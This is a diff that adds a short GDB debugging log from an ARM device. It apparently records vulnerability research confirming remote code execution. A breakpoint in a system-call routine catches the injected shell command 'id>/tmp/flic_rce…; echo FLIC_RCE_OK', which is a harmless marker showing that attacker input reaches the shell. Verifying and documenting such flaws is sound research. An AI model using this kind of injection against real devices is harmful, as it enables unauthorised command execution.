@@ -1,0 +1,12 @@
+The target architecture is set to "arm".
+warning: No executable has been specified and target does not support
+determining executable automatically.  Try using the "file" command.
+0x3ffd97d0 in ?? ()
+Hardware assisted breakpoint 1 at 0x3f9f1f98
+[New Thread 1.264318]
+[Switching to Thread 1.264318]
+
+Thread 2 hit Breakpoint 1, 0x3f9f1f98 in ?? ()
+SYSTEM pc=0x3f9f1f98 r0=0x3ef03d18 lr=0x3f81a03c
+0x3ef03d18:	"id>/tmp/flic_rce 2>&1; echo FLIC_RCE_OK>>/tmp/flic_rce"
+0x3f823ac8:	0x3f9f1f98
